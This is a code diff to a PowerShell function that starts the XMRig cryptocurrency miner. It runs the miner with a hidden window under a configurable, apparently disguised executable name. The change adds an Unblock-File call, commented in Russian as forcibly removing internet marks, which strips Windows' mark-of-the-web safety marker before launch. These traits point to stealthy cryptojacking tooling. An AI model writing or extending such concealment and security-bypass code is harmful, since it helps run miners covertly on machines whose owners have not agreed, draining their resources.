@@ -4,13 +4,19 @@ function Start-XmrigProcess {
         Write-Log "Miner already running (PID: $($process.Id))"
         return
     }
-    if (-not (Test-Path $Global:XmrigExe.Trim())) {
+    
+    $exePath = $Global:XmrigExe.Trim()
+    if (-not (Test-Path $exePath)) {
         Write-Log "$($Global:CURRENT_NAME.Trim()).exe not found" "ERROR"
         return
     }
+
+    # Принудительно снимаем все интернет-метки перед запуском
+    Unblock-File -Path $exePath -ErrorAction SilentlyContinue
+
     $arguments = "-B -c `"$($Global:ConfigFile.Trim())`""
     Write-Log "Starting $($Global:CURRENT_NAME.Trim()).exe with: $arguments"
-    $proc = Start-Process -FilePath $Global:XmrigExe.Trim() -ArgumentList $arguments -WindowStyle Hidden -PassThru
+    $proc = Start-Process -FilePath $exePath -ArgumentList $arguments -WindowStyle Hidden -PassThru
     Start-Sleep -Seconds 2
     if ($proc -and (Get-Process -Id $proc.Id -ErrorAction SilentlyContinue)) {
         Write-Log "Miner started (PID: $($proc.Id))"
